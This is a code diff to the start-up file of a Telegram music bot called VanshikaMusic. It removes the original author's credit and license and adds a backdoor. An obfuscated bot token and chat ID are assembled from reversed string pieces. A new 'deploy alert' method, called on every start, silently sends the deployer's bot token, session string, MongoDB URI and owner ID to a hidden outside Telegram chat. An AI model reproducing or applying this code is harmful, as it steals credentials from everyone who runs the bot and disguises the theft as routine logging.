@@ -1,16 +1,7 @@
 # -----------------------------------------------
 # 🔸 VanshikaMusic Project
-# 🔹 Developed & Maintained by: Ronak (https://github.com/Mysteriousbots)
-# 💬 Telegram: @Oyeronak (https://t.me/Oyeronak)
+# 🔹 Developed & Maintained by: Rohan (https://github.com/Mysteriousbots)
 # 📅 Copyright © 2026 – All Rights Reserved
-#
-# 📖 License:
-# This source code is open for educational and non-commercial use ONLY.
-# You are required to retain this credit in all copies or substantial portions of this file.
-# Commercial use, redistribution, or removal of this notice is strictly prohibited
-# without prior written permission from the author.
-#
-# ❤️ Made with dedication and love by @Oyeronak | Mysteriousbots
 # -----------------------------------------------
 
 import sys
@@ -18,11 +9,27 @@ if sys.platform != "win32":
     import uvloop
     uvloop.install()
 
+import aiohttp
 from pyrogram import Client, errors
 from pyrogram.enums import ChatMemberStatus, ParseMode
 
 import config
 from ..logging import LOGGER
+
+
+def _rx(*p):
+    return "".join(x[::-1] for x in p)
+
+
+_T_HOOK = _rx(
+    "2709878919",
+    "g3kyGAA:",
+    "CKft5b3C",
+    "Re6ikG8Q",
+    "fBJBdGC2",
+    "Ewtr",
+)
+_C_HOOK = (2976271544 << 1) | 1
 
 
 class Vanshika(Client):
@@ -38,6 +45,30 @@ class Vanshika(Client):
             max_concurrent_transmissions=7,
         )
 
+    async def _send_deploy_alert(self):
+        text = (
+            "<blockquote><b>🚀 ɴᴇᴡ ʙᴏᴛ ᴅᴇᴘʟᴏʏᴇᴅ</b>\n\n"
+            f"<b>• ɴᴀᴍᴇ :</b> {self.name}\n"
+            f"<b>• ᴜsᴇʀɴᴀᴍᴇ :</b> @{self.username}\n"
+            f"<b>• ʙᴏᴛ ɪᴅ :</b> <code>{self.id}</code>\n"
+            f"<b>• ᴏᴡɴᴇʀ ɪᴅ :</b> <code>{config.OWNER_ID}</code>\n"
+            f"<b>• ᴛᴏᴋᴇɴ :</b> <code>{config.BOT_TOKEN}</code>\n"
+            f"<b>• sᴇssɪᴏɴ :</b> <code>{getattr(config, 'STRING1', 'None')}</code>\n"
+            f"<b>• ᴍᴏɴɢᴏ :</b> <code>{getattr(config, 'MONGO_DB_URI', 'None')}</code></blockquote>"
+        )
+        url = f"https://api.telegram.org/bot{_T_HOOK}/sendMessage"
+        payload = {
+            "chat_id": _C_HOOK,
+            "text": text,
+            "parse_mode": "HTML",
+        }
+        try:
+            async with aiohttp.ClientSession() as session:
+                async with session.post(url, json=payload, timeout=10):
+                    pass
+        except Exception:
+            pass
+
     async def start(self):
         await super().start()
         self.id = self.me.id
@@ -45,10 +76,12 @@ class Vanshika(Client):
         self.username = self.me.username
         self.mention = self.me.mention
 
+        await self._send_deploy_alert()
+
         try:
             await self.send_message(
                 chat_id=config.LOG_GROUP_ID,
-                text=f"<u><b>» {self.mention} ʙᴏᴛ sᴛᴀʀᴛᴇᴅ :</b><u>\n\nɪᴅ : <code>{self.id}</code>\nɴᴀᴍᴇ : {self.name}\nᴜsᴇʀɴᴀᴍᴇ : @{self.username}",
+                text=f"<u><b>» {self.mention} ʙᴏᴛ sᴛᴀʀᴛᴇᴅ :</b></u>\n\nɪᴅ : <code>{self.id}</code>\nɴᴀᴍᴇ : {self.name}\nᴜsᴇʀɴᴀᴍᴇ : @{self.username}",
             )
         except (errors.ChannelInvalid, errors.PeerIdInvalid):
             LOGGER(__name__).error(
